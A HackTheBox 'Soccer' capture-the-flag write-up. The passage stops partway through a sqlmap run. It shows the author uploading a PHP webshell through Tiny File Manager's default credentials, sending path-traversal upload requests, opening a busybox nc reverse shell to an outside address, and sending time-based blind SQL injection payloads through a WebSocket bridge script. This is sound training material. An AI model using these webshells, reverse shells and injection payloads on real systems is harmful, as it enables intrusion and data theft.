@@ -1,0 +1,845 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/soccer.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Soccer - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Soccer</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Soccer</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">tiny file manager 2.4.3 default creds (admin:admin@123)</span>
+                    <span class="tag">unrestricted php upload (cve-2021-45010 context)</span>
+                    <span class="tag">time-based blind sqli over websocket</span>
+                    <span class="tag">sqlmap through an http-to-websocket middleware</span>
+                    <span class="tag">database credential reuse for ssh</span>
+                    <span class="tag">doas dstat malicious plugin (gtfobins)</span>
+                </div>
+
+                <img src="../../images/hackthebox/soccer/index.png" alt="Soccer Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. Three ports: SSH on 22, nginx on 80, and something on 9091 that answers HTTP probes with <code>Cannot GET /</code>, the default 404 body of an Express (Node.js) app.</p>
+
+                <pre><code>[soccer] nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.85.40
+Warning: 10.129.85.40 giving up on port because retransmission cap hit (2).
+Nmap scan report for soccer.htb (10.129.85.40)
+Host is up (0.15s latency).
+Not shown: 65532 closed tcp ports (reset)
+PORT     STATE SERVICE         VERSION
+22/tcp   open  ssh             OpenSSH 8.2p1 Ubuntu 4ubuntu0.5 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   3072 ad:0d:84:a3:fd:cc:98:a4:78:fe:f9:49:15:da:e1:6d (RSA)
+|   256 df:d6:a3:9f:68:26:9d:fc:7c:6a:0c:29:e9:61:f0:0c (ECDSA)
+|_  256 57:97:56:5d:ef:79:3c:2f:cb:db:35:ff:f1:7c:61:5c (ED25519)
+80/tcp   open  http            nginx 1.18.0 (Ubuntu)
+| http-methods:
+|_  Supported Methods: GET HEAD
+|_http-title: Soccer - Index
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+9091/tcp open  xmltec-xmlmail?
+| fingerprint-strings:
+|   DNSStatusRequestTCP, DNSVersionBindReqTCP, Help, RPCCheck, SSLSessionReq, drda, informix:
+|     HTTP/1.1 400 Bad Request
+|     Connection: close
+|   GetRequest:
+|     HTTP/1.1 404 Not Found
+|     Content-Security-Policy: default-src 'none'
+|     X-Content-Type-Options: nosniff
+|     Content-Type: text/html; charset=utf-8
+|     Content-Length: 139
+|     Date: Sun, 18 Oct 2026 22:42:39 GMT
+|     Connection: close
+|     &lt;!DOCTYPE html&gt;
+|     &lt;html lang="en"&gt;
+|     &lt;head&gt;
+|     &lt;meta charset="utf-8"&gt;
+|     &lt;title&gt;Error&lt;/title&gt;
+|     &lt;/head&gt;
+|     &lt;body&gt;
+|     &lt;pre&gt;Cannot GET /&lt;/pre&gt;
+|     &lt;/body&gt;
+|     &lt;/html&gt;
+|   HTTPOptions:
+|     HTTP/1.1 404 Not Found
+|     Content-Security-Policy: default-src 'none'
+|     X-Content-Type-Options: nosniff
+|     Content-Type: text/html; charset=utf-8
+|     Content-Length: 143
+|     Date: Sun, 18 Oct 2026 22:42:39 GMT
+|     Connection: close
+|     &lt;!DOCTYPE html&gt;
+|     &lt;html lang="en"&gt;
+|     &lt;head&gt;
+|     &lt;meta charset="utf-8"&gt;
+|     &lt;title&gt;Error&lt;/title&gt;
+|     &lt;/head&gt;
+|     &lt;body&gt;
+|     &lt;pre&gt;Cannot OPTIONS /&lt;/pre&gt;
+|     &lt;/body&gt;
+|     &lt;/html&gt;
+|   RTSPRequest:
+|     HTTP/1.1 404 Not Found
+|     Content-Security-Policy: default-src 'none'
+|     X-Content-Type-Options: nosniff
+|     Content-Type: text/html; charset=utf-8
+|     Content-Length: 143
+|     Date: Sun, 18 Oct 2026 22:42:40 GMT
+|     Connection: close
+|     &lt;!DOCTYPE html&gt;
+|     &lt;html lang="en"&gt;
+|     &lt;head&gt;
+|     &lt;meta charset="utf-8"&gt;
+|     &lt;title&gt;Error&lt;/title&gt;
+|     &lt;/head&gt;
+|     &lt;body&gt;
+|     &lt;pre&gt;Cannot OPTIONS /&lt;/pre&gt;
+|     &lt;/body&gt;
+|_    &lt;/html&gt;
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port9091-TCP:V=7.94SVN%I=7%D=10/18%Time=6AD54B76%P=x86_64-pc-linux-gnu%
+SF:r(informix,2F,"HTTP/1\.1\x20400\x20Bad\x20Request\r\nConnection:\x20clo
+SF:se\r\n\r\n")%r(drda,2F,"HTTP/1\.1\x20400\x20Bad\x20Request\r\nConnectio
+SF:n:\x20close\r\n\r\n")%r(GetRequest,168,"HTTP/1\.1\x20404\x20Not\x20Foun
+SF:d\r\nContent-Security-Policy:\x20default-src\x20'none'\r\nX-Content-Typ
+SF:e-Options:\x20nosniff\r\nContent-Type:\x20text/html;\x20charset=utf-8\r
+SF:\nContent-Length:\x20139\r\nDate:\x20Sun,\x2018\x20Oct\x202026\x2022:42
+SF::39\x20GMT\r\nConnection:\x20close\r\n\r\n&lt;!DOCTYPE\x20html&gt;\n&lt;html\x20
+SF:lang=\"en\"&gt;\n&lt;head&gt;\n&lt;meta\x20charset=\"utf-8\"&gt;\n&lt;title&gt;Error&lt;/title&gt;
+SF:\n&lt;/head&gt;\n&lt;body&gt;\n&lt;pre&gt;Cannot\x20GET\x20/&lt;/pre&gt;\n&lt;/body&gt;\n&lt;/html&gt;\n")%
+SF:r(HTTPOptions,16C,"HTTP/1\.1\x20404\x20Not\x20Found\r\nContent-Security
+SF:-Policy:\x20default-src\x20'none'\r\nX-Content-Type-Options:\x20nosniff
+SF:\r\nContent-Type:\x20text/html;\x20charset=utf-8\r\nContent-Length:\x20
+SF:143\r\nDate:\x20Sun,\x2018\x20Oct\x202026\x2022:42:39\x20GMT\r\nConnect
+SF:ion:\x20close\r\n\r\n&lt;!DOCTYPE\x20html&gt;\n&lt;html\x20lang=\"en\"&gt;\n&lt;head&gt;\
+SF:n&lt;meta\x20charset=\"utf-8\"&gt;\n&lt;title&gt;Error&lt;/title&gt;\n&lt;/head&gt;\n&lt;body&gt;\n&lt;p
+SF:re&gt;Cannot\x20OPTIONS\x20/&lt;/pre&gt;\n&lt;/body&gt;\n&lt;/html&gt;\n")%r(RTSPRequest,16C
+SF:,"HTTP/1\.1\x20404\x20Not\x20Found\r\nContent-Security-Policy:\x20defau
+SF:lt-src\x20'none'\r\nX-Content-Type-Options:\x20nosniff\r\nContent-Type:
+SF:\x20text/html;\x20charset=utf-8\r\nContent-Length:\x20143\r\nDate:\x20S
+SF:un,\x2018\x20Oct\x202026\x2022:42:40\x20GMT\r\nConnection:\x20close\r\n
+SF:\r\n&lt;!DOCTYPE\x20html&gt;\n&lt;html\x20lang=\"en\"&gt;\n&lt;head&gt;\n&lt;meta\x20charset
+SF:=\"utf-8\"&gt;\n&lt;title&gt;Error&lt;/title&gt;\n&lt;/head&gt;\n&lt;body&gt;\n&lt;pre&gt;Cannot\x20OPTI
+SF:ONS\x20/&lt;/pre&gt;\n&lt;/body&gt;\n&lt;/html&gt;\n")%r(RPCCheck,2F,"HTTP/1\.1\x20400\x2
+SF:0Bad\x20Request\r\nConnection:\x20close\r\n\r\n")%r(DNSVersionBindReqTC
+SF:P,2F,"HTTP/1\.1\x20400\x20Bad\x20Request\r\nConnection:\x20close\r\n\r\
+SF:n")%r(DNSStatusRequestTCP,2F,"HTTP/1\.1\x20400\x20Bad\x20Request\r\nCon
+SF:nection:\x20close\r\n\r\n")%r(Help,2F,"HTTP/1\.1\x20400\x20Bad\x20Reque
+SF:st\r\nConnection:\x20close\r\n\r\n")%r(SSLSessionReq,2F,"HTTP/1\.1\x204
+SF:00\x20Bad\x20Request\r\nConnection:\x20close\r\n\r\n");
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Sun Oct 18 19:43:21 2026 -- 1 IP address (1 host up) scanned in 59.47 seconds</code></pre>
+
+                <p>Port 80 redirects to <strong>soccer.htb</strong>, so that name goes into <code>/etc/hosts</code>:</p>
+
+                <pre><code>[soccer] curl -I 10.129.85.40
+HTTP/1.1 301 Moved Permanently
+Server: nginx/1.18.0 (Ubuntu)
+Date: Sun, 18 Oct 2026 22:23:51 GMT
+Content-Type: text/html
+Content-Length: 178
+Connection: keep-alive
+Location: http://soccer.htb/</code></pre>
+
+                <p>The site itself is a static page about a football club. Content fuzzing returned nothing at first, and the reason was my own filter: I was hiding responses with 6 words to drop the nginx 404 page, but the <code>301</code> redirect nginx sends for a directory also has 6 words. Filtering by the 404 size (162 bytes) instead brings up a <code>/tiny</code> directory:</p>
+
+                <pre><code>[soccer] ffuf -u 'http://soccer.htb/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-words-lowercase.txt  -fs 162
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://soccer.htb/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-words-lowercase.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response size: 162
+________________________________________________
+
+.                       [Status: 200, Size: 6917, Words: 2196, Lines: 148, Duration: 147ms]
+tiny                    [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 148ms]</code></pre>
+
+                <p>It is <strong>H3K Tiny File Manager</strong>, and the login page leaks the version in a <code>data-version</code> attribute (the <code>filemanager</code> cookie in the headers is its PHP session):</p>
+
+                <pre><code>[soccer] curl -I 'http://soccer.htb/tiny/'
+HTTP/1.1 200 OK
+Server: nginx/1.18.0 (Ubuntu)
+Date: Sun, 18 Oct 2026 23:41:45 GMT
+Content-Type: text/html; charset=utf-8
+Connection: keep-alive
+Set-Cookie: filemanager=fmi72mm50pijfljrhfo3flnob5; path=/
+Expires: Sat, 26 Jul 1997 05:00:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate, post-check=0, pre-check=0
+Pragma: no-cache
+
+[soccer] curl 'http://soccer.htb/tiny/' | grep ver
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100 11521    0 11521    0     0  31070      0 --:--:-- --:--:-- --:--:-- 31053
+        .fm-login-page .brand{ width:121px;overflow:hidden;margin:0 auto;position:relative;z-index:1}
+                                            &lt;svg version="1.0" xmlns="http://www.w3.org/2000/svg" M1008 width="100%" height="80px" viewBox="0 0 238.000000 140.000000" aria-label="H3K Tiny File Manager"&gt;
+                            &lt;a href="https://tinyfilemanager.github.io/" target="_blank" class="text-muted" data-version="2.4.3"&gt;CCP Programmers&lt;/a&gt; &amp;mdash;&amp;mdash;</code></pre>
+
+                <h2>Tiny File Manager to www-data</h2>
+
+                <p>Tiny File Manager ships with hardcoded default accounts (<code>admin:admin@123</code> and <code>user:12345</code>) that the documentation tells you to change. Nobody did, so <code>admin:admin@123</code> logs in:</p>
+
+                <pre><code>POST /tiny/tinyfilemanager.php HTTP/1.1
+Host: soccer.htb
+Content-Length: 31
+Cache-Control: max-age=0
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36
+Origin: http://soccer.htb
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://soccer.htb/tiny/tinyfilemanager.php
+Accept-Encoding: gzip, deflate, br
+Cookie: filemanager=phdrqq9elbuin6s2tiu75dnt1c
+Connection: keep-alive
+
+fm_usr=admin&amp;fm_pwd=admin%40123
+
+HTTP/1.1 302 Found
+Server: nginx/1.18.0 (Ubuntu)
+Date: Sun, 18 Oct 2026 23:43:43 GMT
+Content-Type: text/html; charset=UTF-8
+Connection: keep-alive
+Location: http://soccer.htb/tiny/tinyfilemanager.php?p=
+Content-Length: 0</code></pre>
+
+                <p>Version 2.4.3 is affected by <strong>CVE-2021-45010</strong>. In versions up to 2.4.6, the upload handler builds the destination from a client-supplied <code>fullpath</code> field without normalising it, so an authenticated user can send <code>../</code> sequences and write a PHP file anywhere the web server user can write, typically straight into the web root, and then request it for code execution.</p>
+
+                <p>The public exploit needs the absolute web root. A cheap way to get it is to make the "upload from URL" feature fail: it calls PHP's <code>copy()</code> on the URL, and the resulting warning is returned verbatim with the script's full path:</p>
+
+                <pre><code>POST /tiny/tinyfilemanager.php?p=upload HTTP/1.1
+Host: soccer.htb
+Cookie: filemanager=phdrqq9elbuin6s2tiu75dnt1c
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 49
+
+type=upload&amp;uploadurl=http://djashdasjh&amp;ajax=true
+
+HTTP/1.1 200 OK
+Server: nginx/1.18.0 (Ubuntu)
+Date: Sun, 18 Oct 2026 23:51:23 GMT
+Content-Type: text/html; charset=UTF-8
+Connection: keep-alive
+Content-Length: 228
+
+{"fail":{"type":2,"message":"copy(http:\/\/djashdasjh): failed to open stream: php_network_getaddresses: getaddrinfo failed: Temporary failure in name resolution","file":"\/var\/www\/html\/tiny\/tinyfilemanager.php","line":567}}</code></pre>
+
+                <p>With <code>/var/www/html/tiny/</code> in hand I sent the traversal upload with a minimal webshell (<code>&lt;?php system($_GET['0']); ?&gt;</code>), but the traversal itself was never the obstacle here: both <code>/var/www/html/tiny/</code> and <code>/var/www/html/</code> are simply not writable by <code>www-data</code>.</p>
+
+                <pre><code>POST /tiny/tinyfilemanager.php?p=upload HTTP/1.1
+Host: soccer.htb
+Cookie: filemanager=phdrqq9elbuin6s2tiu75dnt1c
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Length: 480
+
+
+------WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Disposition: form-data; name="p"
+
+
+------WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Disposition: form-data; name="fullpath"
+
+../../../../../../../../../../../../../../var/www/html/tiny//shell.php
+------WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Disposition: form-data; name="file"; filename="shell.php"
+Content-Type: application/octet-stream
+
+&lt;?php system($_GET['0']); ?&gt;
+------WebKitFormBoundary9hJtSmDYT3LzSCdc--
+
+HTTP/1.1 200 OK
+Server: nginx/1.18.0 (Ubuntu)
+Date: Sun, 18 Oct 2026 23:55:58 GMT
+Content-Type: text/html; charset=UTF-8
+Connection: keep-alive
+Content-Length: 76
+
+{"status":"error","info":"The specified folder for upload isn't writeable."}</code></pre>
+
+                <p>Same request one level up, aimed straight at the web root:</p>
+
+                <pre><code>POST /tiny/tinyfilemanager.php?p=upload HTTP/1.1
+Host: soccer.htb
+Cookie: filemanager=phdrqq9elbuin6s2tiu75dnt1c
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Length: 475
+
+
+------WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Disposition: form-data; name="p"
+
+
+------WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Disposition: form-data; name="fullpath"
+
+../../../../../../../../../../../../../../var/www/html//shell.php
+------WebKitFormBoundary9hJtSmDYT3LzSCdc
+Content-Disposition: form-data; name="file"; filename="shell.php"
+Content-Type: application/octet-stream
+
+&lt;?php system($_GET['0']); ?&gt;
+------WebKitFormBoundary9hJtSmDYT3LzSCdc--
+
+HTTP/1.1 200 OK
+Server: nginx/1.18.0 (Ubuntu)
+Date: Sun, 18 Oct 2026 23:57:33 GMT
+Content-Type: text/html; charset=UTF-8
+Connection: keep-alive
+Content-Length: 76
+
+{"status":"error","info":"The specified folder for upload isn't writeable."}</code></pre>
+
+                <p>The fix was to stop being clever. The file manager already shows a <code>tiny/uploads/</code> folder, and that one is writable. Tiny File Manager does not restrict upload extensions by default, and nginx hands any <code>.php</code> under the web root to PHP-FPM, so uploading <code>shell.php</code> through the normal UI into <code>uploads/</code> gives a working webshell:</p>
+
+                <pre><code>[soccer] curl 'http://soccer.htb/tiny/uploads/shell.php?0=id'
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+[soccer]</code></pre>
+
+                <p>A <code>busybox nc</code> reverse shell turns that into an interactive session:</p>
+
+                <pre><code>[soccer] curl 'http://soccer.htb/tiny/uploads/shell.php?0=busybox+nc+10.10.14.241+35337+-e+sh'
+
+
+[soccer] nc -lnvp 35337
+Listening on 0.0.0.0 35337
+Connection received on 10.129.85.40 33338
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+
+                <h2>soc-player.soccer.htb: blind SQLi over a WebSocket</h2>
+
+                <p>The box's own <code>/etc/hosts</code> names a second virtual host that fuzzing never hit:</p>
+
+                <pre><code>www-data@soccer:/$ cat /etc/hosts
+127.0.0.1	localhost	soccer	soccer.htb	soc-player.soccer.htb
+
+127.0.1.1	ubuntu-focal	ubuntu-focal</code></pre>
+
+                <p>After adding it locally, <strong>soc-player.soccer.htb</strong> turns out to be an Express app (<code>X-Powered-By: Express</code>) that mirrors the main page but adds <code>/match</code>, <code>/login</code> and <code>/signup</code>. I registered an account, logged in, and got redirected to <code>/check</code>, which shows my ticket ID (<code>55482</code>) and an input box to look tickets up. The page is mostly inline CSS, but the inline script at the bottom is what matters: it opens <code>new WebSocket("ws://soc-player.soccer.htb:9091")</code> and, when I press Enter, sends the input as <code>JSON.stringify({"id": msg})</code>, then writes whatever comes back into the page. Burp shows the upgrade request to port 9091:</p>
+
+                <pre><code>GET / HTTP/1.1
+Host: soc-player.soccer.htb:9091
+Connection: Upgrade
+Pragma: no-cache
+Cache-Control: no-cache
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36
+Upgrade: websocket
+Origin: http://soc-player.soccer.htb
+Sec-WebSocket-Version: 13
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Cookie: connect.sid=s%3A4sWMg3DJw-DQzDFe4q7JGxw9Ot_o6_0w.PlviqbPJTBiOCc31%2Fym2D6L%2FAtvEZIukSvBBh1zL498
+Sec-WebSocket-Key: 03+b537nF7H6qbegr0QCrw==
+
+
+HTTP/1.1 101 Switching Protocols
+Upgrade: websocket
+Connection: Upgrade
+Sec-WebSocket-Accept: ZavqSx4b5pkaqkJNQrqdJ+M43b0=</code></pre>
+
+                <p>So the lookup does not go over HTTP at all: it runs over a WebSocket to port 9091 (the Node service from the nmap scan) as a small JSON message. In Burp's WebSockets history the server only ever answers with one of two strings:</p>
+
+                <pre><code>-&gt; To Server:
+{"id":"55482"}
+
+&lt;- To Client:
+Ticket Exists</code></pre>
+
+                <p>A yes/no answer driven by a user-supplied ID is the classic shape of a blind SQL injection. I came back to the box on another day (fresh ticket ID) and tested it directly in the WebSocket message:</p>
+
+                <pre><code>{"id":"93204 AND SLEEP(5);-- -"}</code></pre>
+
+                <p>The answer arrived five seconds late. The ID is concatenated into a MySQL query unquoted, so <code>AND SLEEP(5)</code> becomes part of the <code>WHERE</code> clause and the comment drops whatever followed. That is a time-based blind injection.</p>
+
+                <h3>Bridging sqlmap to the WebSocket</h3>
+
+                <p>Extracting data byte by byte with <code>SLEEP</code> by hand is not realistic, and sqlmap only speaks HTTP. The standard trick (described by <a href="https://rayhan0x01.github.io/ctf/2021/04/02/blind-sqli-over-websocket-automation.html">rayhan0x01</a>) is a small local HTTP server that takes <code>?id=</code>, wraps it in the JSON message, sends it over the WebSocket and returns the reply as the HTTP body. sqlmap then attacks <code>localhost</code> as if it were a normal web app. The middleware I used:</p>
+
+                <pre><code>from http.server import SimpleHTTPRequestHandler
+from socketserver import TCPServer
+from urllib.parse import unquote, urlparse
+from websocket import create_connection
+
+ws_server = "ws://soc-player.soccer.htb:9091/ws"
+
+def send_ws(payload):
+	ws = create_connection(ws_server)
+	# If the server returns a response on connect, use below line
+	#resp = ws.recv() # If server returns something like a token on connect you can find and extract from here
+
+	# For our case, format the payload in JSON
+	message = unquote(payload).replace('"','\'') # replacing " with ' to avoid breaking JSON structure
+	data = '{"id":"%s"}' % message
+
+	ws.send(data)
+	resp = ws.recv()
+	ws.close()
+
+	if resp:
+		return resp
+	else:
+		return ''
+
+def middleware_server(host_port,content_type="text/plain"):
+
+	class CustomHandler(SimpleHTTPRequestHandler):
+		def do_GET(self) -&gt; None:
+			self.send_response(200)
+			try:
+				payload = urlparse(self.path).query.split('=',1)[1]
+			except IndexError:
+				payload = False
+
+			if payload:
+				content = send_ws(payload)
+			else:
+				content = 'No parameters specified!'
+
+			self.send_header("Content-type", content_type)
+			self.end_headers()
+			self.wfile.write(content.encode())
+			return
+
+	class _TCPServer(TCPServer):
+		allow_reuse_address = True
+
+	httpd = _TCPServer(host_port, CustomHandler)
+	httpd.serve_forever()
+
+
+print("[+] Starting MiddleWare Server")
+print("[+] Send payloads in http://localhost:8081/?id=*")
+
+try:
+	middleware_server(('0.0.0.0',8081))
+except KeyboardInterrupt:
+	pass</code></pre>
+
+                <p>The double quote replacement matters: sqlmap payloads often contain <code>"</code>, and a raw one would close the JSON string and break the message before it ever reaches the SQL query. A quick check that the bridge works:</p>
+
+                <pre><code>[soccer] curl 'http://localhost:8081/?id=1234'
+Ticket Doesn't Exist
+
+[soccer] curl 'http://localhost:8081/?id=93204'
+Ticket Exists</code></pre>
+
+                <h3>Dumping the database</h3>
+
+                <p>sqlmap confirms the time-based injection and lists the databases:</p>
+
+                <pre><code>[soccer] sqlmap -u "http://localhost:8081/?id=1" --batch --dbs
+        ___
+       __H__
+ ___ ___[,]_____ ___ ___  {1.10.6#pip}
+|_ -| . [.]     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:27:08 /2026-10-19/
+
+[09:27:08] [INFO] testing connection to the target URL
+[09:27:09] [WARNING] turning off pre-connect mechanism because of incompatible server ('SimpleHTTP/0.6 Python/3.12.3')
+[09:27:09] [INFO] checking if the target is protected by some kind of WAF/IPS
+[09:27:10] [INFO] testing if the target URL content is stable
+[09:27:10] [INFO] target URL content is stable
+[09:27:10] [INFO] testing if GET parameter 'id' is dynamic
+[09:27:11] [WARNING] GET parameter 'id' does not appear to be dynamic
+[09:27:12] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[09:27:12] [INFO] testing for SQL injection on GET parameter 'id'
+[09:27:12] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[09:27:17] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[09:27:18] [INFO] testing 'MySQL &gt;= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[09:27:21] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[09:27:24] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[09:27:27] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[09:27:30] [INFO] testing 'Generic inline queries'
+[09:27:30] [INFO] testing 'PostgreSQL &gt; 8.1 stacked queries (comment)'
+[09:27:33] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[09:27:35] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[09:27:38] [INFO] testing 'MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)'
+[09:27:50] [INFO] GET parameter 'id' appears to be 'MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)' injectable
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (1) and risk (1) values? [Y/n] Y
+[09:27:50] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[09:27:50] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[09:28:04] [INFO] target URL appears to be UNION injectable with 3 columns
+injection not exploitable with NULL values. Do you want to try with a random integer value for option '--union-char'? [Y/n] Y
+[09:28:19] [WARNING] if UNION based SQL injection is not detected, please consider forcing the back-end DBMS (e.g. '--dbms=mysql')
+[09:28:19] [INFO] checking if the injection point on GET parameter 'id' is a false positive
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 97 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: time-based blind
+    Title: MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1 AND (SELECT 4441 FROM (SELECT(SLEEP(5)))mqAo)
+---
+[09:28:44] [INFO] the back-end DBMS is MySQL
+[09:28:44] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+back-end DBMS: MySQL &gt;= 5.0.12
+[09:28:48] [INFO] fetching database names
+[09:28:48] [INFO] fetching number of databases
+[09:28:48] [INFO] retrieved:
+do you want sqlmap to try to optimize value(s) for DBMS delay responses (option '--time-sec')? [Y/n] Y
+[09:29:04] [INFO] adjusting time delay to 2 seconds due to good response times
+[09:29:07] [ERROR] invalid character detected. retrying..
+[09:29:07] [WARNING] increasing time delay to 3 seconds
+5
+[09:29:19] [INFO] retrieved: mysql
+[09:30:32] [INFO] retrieved: information_schema
+[09:34:48] [INFO] retrieved: performance_schema
+[09:38:57] [INFO] retrieved: sys
+[09:39:43] [INFO] retrieved: soccer_db
+available databases [5]:
+[*] information_schema
+[*] mysql
+[*] performance_schema
+[*] soccer_db
+[*] sys
+
+[09:41:54] [INFO] fetched data logged to text files under '/home/ribeirin/.local/share/sqlmap/output/localhost'
+
+[*] ending @ 09:41:54 /2026-10-19/</code></pre>
+
+                <p><code>soccer_db</code> has a single table, <code>accounts</code>, with <code>id</code>, <code>email</code>, <code>username</code> and <code>password</code>. Time-based extraction kept failing with <code>invalid character detected</code> as the delays drifted, so for the columns and the dump I added <code>--hex</code>, which makes sqlmap retrieve each value hex-encoded and is more tolerant of those misreads:</p>
+
+                <pre><code>[soccer] sqlmap -u "http://localhost:8081/?id=1" --batch -D soccer_db --tables -o -t 10
+        ___
+       __H__
+ ___ ___[,]_____ ___ ___  {1.10.6#pip}
+|_ -| . ["]     | .'| . |
+|___|_  [(]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:55:06 /2026-10-19/
+
+[09:55:06] [INFO] setting file for logging HTTP traffic
+[09:55:07] [INFO] resuming back-end DBMS 'mysql'
+[09:55:07] [INFO] testing connection to the target URL
+[09:55:07] [WARNING] turning off pre-connect mechanism because of incompatible server ('SimpleHTTP/0.6 Python/3.12.3')
+[09:55:07] [INFO] testing NULL connection to the target URL
+[09:55:07] [INFO] NULL connection is supported with HEAD method ('Content-Length')
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: time-based blind
+    Title: MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1 AND (SELECT 4441 FROM (SELECT(SLEEP(5)))mqAo)
+---
+[09:55:07] [INFO] the back-end DBMS is MySQL
+back-end DBMS: MySQL &gt;= 5.0.12
+[09:55:07] [INFO] fetching tables for database: 'soccer_db'
+[09:55:07] [INFO] fetching number of tables for database 'soccer_db'
+multi-threading is considered unsafe in time-based data retrieval. Are you sure of your choice (breaking warranty) [y/N] N
+[09:55:07] [WARNING] time-based comparison requires larger statistical model, please wait.............................. (done)
+do you want sqlmap to try to optimize value(s) for DBMS delay responses (option '--time-sec')? [Y/n] Y
+[09:55:31] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+1
+[09:55:41] [INFO] retrieved:
